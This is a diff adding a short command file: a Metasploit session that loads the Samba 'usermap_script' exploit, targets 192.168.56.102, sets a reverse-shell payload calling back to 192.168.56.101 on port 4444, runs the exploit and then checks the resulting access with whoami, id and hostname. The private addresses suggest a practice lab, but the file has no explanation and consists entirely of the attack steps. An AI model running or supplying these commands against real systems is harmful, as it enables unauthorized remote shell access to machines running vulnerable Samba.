@@ -1,0 +1,15 @@
+msfconsole
+search samba
+use exploit/multi/samba/usermap_script
+info
+show options
+set RHOSTS 192.168.56.102
+set PAYLOAD cmd/unix/reverse
+set LHOST 192.168.56.101
+set LPORT 4444
+show options
+check
+exploit
+whoami
+id
+hostname
